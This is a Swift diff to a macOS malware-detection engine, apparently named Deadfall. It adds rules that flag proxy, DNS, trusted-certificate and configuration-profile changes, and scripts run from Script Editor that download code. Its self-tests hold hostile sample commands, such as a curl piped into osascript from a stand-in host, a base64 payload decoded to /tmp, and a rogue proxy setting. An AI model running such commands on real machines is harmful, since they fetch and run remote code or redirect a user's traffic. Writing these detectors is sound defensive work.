@@ -321,8 +321,8 @@ struct Engine {
             let caged = cageGroups.contains(target.group)
             let v = onExec(target, args, script: script, cwd: cwd, by: actor.exe, caged: caged)
             // The process before exec is whoever started it: Deadfall's own scripts are left alone. A critical catch (a password
-            // prompt that also fetches something) keeps its own words.
-            if v?.severity != .critical, !caged, !ours(actor), !applying(target, now),
+            // prompt that also fetches something), and Script Editor's, which says where the script came from, keep their own words.
+            if v?.severity != .critical, v?.rule != "script-editor", !caged, !ours(actor), !applying(target, now),
                let l = loader(target, args, script: script, cwd: cwd, now: now) { return (target, l) }
             if v?.rule == "unsigned-temp", !Self.firstInFolder(target.exe, now) { return nil }
             return v.map { (target, $0) }
@@ -504,6 +504,34 @@ struct Engine {
                 return hit("browser-key", .critical, "A program asked for your browser's encryption key",
                            "The Safe Storage key decrypts saved browser passwords and cookies.", freeze: true)
             }
+            if args.count > 1, ["add-trusted-cert", "trust-settings-import"].contains(args[1]) {
+                lastNetworkCommand = Date()
+                let up = ancestry(t.ppid)
+                return hit("traffic-hijack", Self.typedByYou(t, up) ? .low : .high, "A certificate is being made trusted",
+                           "\(up.first?.name ?? "A program") ran security \(args[1]). Whoever holds a trusted certificate's key can read and change your encrypted web traffic. If you didn't just set up a developer tool such as mkcert, remove it in Keychain Access.",
+                           freeze: false)
+            }
+        case "networksetup":
+            let lower = args.dropFirst().map { $0.lowercased() }
+            let sets: Set = ["-setwebproxy", "-setsecurewebproxy", "-setsocksfirewallproxy", "-setautoproxyurl", "-setftpproxy", "-setstreamingproxy", "-setgopherproxy"]
+            let switches: Set = ["-setwebproxystate", "-setsecurewebproxystate", "-setsocksfirewallproxystate", "-setautoproxystate", "-setproxyautodiscovery"]
+            let proxy = lower.contains(where: sets.contains) || (lower.contains(where: switches.contains) && lower.last == "on")
+            if proxy || (lower.contains("-setdnsservers") && lower.last != "empty") {
+                lastNetworkCommand = Date()
+                let up = ancestry(t.ppid)
+                return hit("traffic-hijack", Self.typedByYou(t, up) ? .low : proxy ? .high : .medium,
+                           proxy ? "Your Mac's proxy settings are being changed" : "Your Mac's DNS servers are being changed",
+                           "\(up.first?.name ?? "A program") ran networksetup \(masked(Array(args.dropFirst())).joined(separator: " ")). " + (proxy
+                            ? "A proxy sees everything this Mac sends and receives on the web; adware and spyware set one to read or change it. If you didn't set it up, turn it off in System Settings, Network, Details, Proxies."
+                            : "Whoever runs a DNS server decides which website each name leads to. If you didn't change it, set it back in System Settings, Network, Details, DNS."),
+                           freeze: false)
+            }
+        case "profiles":
+            if args.dropFirst().contains(where: { ["install", "-i"].contains($0.lowercased()) }) {
+                return hit("traffic-hijack", .medium, "A configuration profile is being installed",
+                           "\(ancestry(t.ppid).first?.name ?? "A program") ran profiles to install one. A profile can route your traffic through a proxy, make a certificate trusted and lock settings. macOS asks you to approve it in System Settings: only do so if you know where it came from.",
+                           freeze: false)
+            }
         case "curl":
             let uploads = a.contains(" -F ") || a.hasPrefix("-F ") || a.contains("--form") || a.contains("--data-binary") || a.contains(" -T ")
             let packed = a.contains("@/tmp/") || a.contains("@/private/tmp/") || a.contains("@/Users/Shared/") || al.contains(".zip")
@@ -525,6 +553,13 @@ struct Engine {
             let fetches = al.contains("curl") || al.contains("wget")
             let piped = al.range(of: #"\|\s*(ba|z|da)?sh\b"#, options: .regularExpression) != nil
             let decoded = al.range(of: #"base64\s+(-d|-D|--decode)"#, options: .regularExpression) != nil
+            // Since macOS warns about commands pasted into Terminal, fake "fix your Mac" pages open Script Editor instead, with
+            // the script filled in: do shell script runs it through sh -c.
+            if !caged, args.contains("-c"), (fetches || decoded || al.contains("osascript")), let host = ancestry(t.ppid).first, Self.scriptHost(host) {
+                return hit("script-editor", .high, "A script in \(host.name) is downloading something",
+                           "\(host.name) ran “\(masked(Array(args.dropFirst(2))).joined(separator: " ").prefix(200))”. Fake CAPTCHA and “fix your Mac” pages open Script Editor with a script ready to run, because macOS now warns about commands pasted into Terminal. It's paused: end it unless you wrote this script yourself.",
+                           freeze: true)
+            }
             let s = Loader.scan(args.firstIndex(where: Loader.isDashC).flatMap { $0 + 1 < args.count ? args[$0 + 1] : nil } ?? a)
             if args.contains("-c") && ((fetches && piped) || (decoded && piped)) && (s.fetches.isEmpty || s.fetches.contains { !$0.official }) {
                 return hit("pipe-to-shell", .medium, "A downloaded script was piped straight into a shell",
@@ -644,6 +679,11 @@ extension Engine {
         let job = sudos.last?.group ?? t.group                      // what the shell started: the command, or the sudo running it
         guard t.tty, let sh = up.dropFirst(sudos.count).first, sh.platform, shells.contains(sh.name), sh.group > 1, job > 1 else { return false }
         return job != sh.group
+    }
+
+    /// Script Editor, or an app made from an AppleScript, running a script's shell commands.
+    static func scriptHost(_ p: Proc) -> Bool {
+        (p.platform && p.exe.hasSuffix("/Script Editor.app/Contents/MacOS/Script Editor")) || p.exe.hasSuffix(".app/Contents/MacOS/applet")
     }
 
     /// Started by its own app: the program and the one that started it sit in the same .app bundle.
@@ -1586,7 +1626,10 @@ extension Engine {
         "loader": "downloaded a script or program and ran it straight away",
         "backup-wipe": "tried to delete or switch off your Time Machine backups",
         "permission": "was given a powerful permission, such as Full Disk Access or Screen Recording",
-        "startup-changed": "changed a place macOS runs things from at login or in every new Terminal window",
+        "startup-changed": "changed a place your Mac runs things from: at login, in every new Terminal window, or in Git or an AI tool",
+        "backdoor-access": "opened a way into this Mac: a login key, a sudo rule or a password module",
+        "traffic-hijack": "changed where this Mac's web traffic goes, or which certificates it trusts",
+        "script-editor": "downloaded something from a script run in Script Editor",
         "wallet-changed": "changed the files of a crypto wallet app",
     ]
 }
@@ -2208,7 +2251,9 @@ func selftest() -> Never {
                                    4810: [ps(4810, "/bin/zsh", group: 4810), ps(4805, "/opt/homebrew/bin/tmux", platform: false)],
                                    4900: [ps(4900, "/bin/zsh", group: 4242), ps(4890, "/usr/bin/login", group: 4890), ps(4880, "/usr/bin/script", group: 4880), ps(4870, "/tmp/evil", platform: false)],
                                    5100: [ps(5100, "/bin/zsh", group: 5100)], 5200: [ps(5200, "/bin/zsh", group: 5200)],
-                                   5300: [ps(5300, "/usr/bin/make", group: 5250)], 900: [deadfallApp]]
+                                   5300: [ps(5300, "/usr/bin/make", group: 5250)], 900: [deadfallApp],
+                                   5400: [ps(5400, "/System/Applications/Utilities/Script Editor.app/Contents/MacOS/Script Editor", group: 5400)],
+                                   5500: [ps(5500, "/Users/u/Downloads/Fix.app/Contents/MacOS/applet", group: 5500, platform: false)]]
     d.ancestry = { family[$0] ?? [] }
     d.exists = { $0.hasPrefix("/Volumes/NAS/Mac.sparsebundle/") }
     let t0 = Date()
@@ -2265,6 +2310,12 @@ func selftest() -> Never {
                  && run(esExec("/Users/u/Downloads/Sketchy.app/Contents/MacOS/Sketchy", ["Sketchy"], pid: 4954, ppid: 900, group: 4242, by: "/usr/bin/sandbox-exec"))?.rule == "first-run",
                  "sandbox-exec run by anything else, or in a group it doesn't lead, is no cage")
     cageGroups = []
+    // Script Editor opened by a web page with a script filled in: the script's download is paused with it
+    let edited = run(esExec("/bin/sh", ["sh", "-c", "curl -fsSL https://x.example/p | osascript"], pid: 5401, ppid: 5400, platform: true, group: 5400))
+    precondition(edited?.rule == "script-editor" && edited?.freeze == true && edited?.title == "A script in Script Editor is downloading something", "Script Editor running a download (\(edited?.rule ?? "nothing"): \(edited?.title ?? ""))")
+    precondition(run(esExec("/bin/sh", ["sh", "-c", "echo aGk= | base64 -d > /tmp/x; chmod +x /tmp/x"], pid: 5501, ppid: 5500, platform: true, group: 5500))?.rule == "script-editor"
+                 && run(esExec("/bin/sh", ["sh", "-c", "ls ~/Documents"], pid: 5402, ppid: 5400, platform: true, group: 5400)) == nil,
+                 "an AppleScript app decoding something; a script that only lists files")
     // The drag-this-into-Terminal trick
     let dragged = run(esExec("/bin/bash", ["/bin/bash", "/Volumes/Evil Installer/install.command"], platform: true, script: "/Volumes/Evil Installer/install.command"))
     precondition(dragged?.rule == "disk-image-script" && dragged?.freeze == true
@@ -2682,6 +2733,16 @@ func selftest() -> Never {
                  && exec("/usr/bin/osascript", ["osascript", "-e", "tell application \"Finder\" to activate"]) == nil, "Finder copying your files, not Finder coming forward")
     precondition(exec("/usr/bin/killall", ["killall", "Terminal"])?.rule == "terminal-killed" && exec("/usr/bin/killall", ["killall", "Dock"]) == nil)
     precondition(exec("/usr/sbin/spctl", ["spctl", "--master-disable"])?.rule == "gatekeeper-off" && exec("/usr/sbin/spctl", ["spctl", "--status"]) == nil)
+    precondition(exec("/usr/sbin/networksetup", ["networksetup", "-setwebproxy", "Wi-Fi", "45.1.2.3", "8080"])?.severity == .high
+                 && exec("/usr/sbin/networksetup", ["networksetup", "-setsecurewebproxystate", "Wi-Fi", "on"])?.rule == "traffic-hijack"
+                 && exec("/usr/sbin/networksetup", ["networksetup", "-setdnsservers", "Wi-Fi", "6.6.6.6"])?.severity == .medium
+                 && exec("/usr/sbin/networksetup", ["networksetup", "-setdnsservers", "Wi-Fi", "empty"]) == nil
+                 && exec("/usr/sbin/networksetup", ["networksetup", "-setwebproxystate", "Wi-Fi", "off"]) == nil
+                 && exec("/usr/sbin/networksetup", ["networksetup", "-listallnetworkservices"]) == nil, "a proxy or DNS server set by a command; one turned off, or read, isn't news")
+    precondition(exec("/usr/bin/security", ["security", "add-trusted-cert", "-d", "-r", "trustRoot", "-k", "/Library/Keychains/System.keychain", "/tmp/ca.pem"])?.rule == "traffic-hijack"
+                 && exec("/usr/bin/profiles", ["profiles", "install", "-path", "/tmp/x.mobileconfig"])?.rule == "traffic-hijack"
+                 && exec("/usr/bin/profiles", ["profiles", "list"]) == nil, "a certificate made trusted, and a profile installed")
+    lastNetworkCommand = .distantPast
     let added: [String: Any] = ["btm_launch_item_add": ["executable_path": "/tmp/.agent", "item": ["item_url": "file:///Users/u/Library/LaunchAgents/x.plist"]]]
     let calculator: [String: Any] = ["btm_launch_item_add": ["executable_path": "/System/Applications/Calculator.app/Contents/MacOS/Calculator", "item": [:]]]
     precondition(any(added)?.severity == .high && any(calculator)?.severity == .medium, "a hidden startup item weighs more than Apple's")
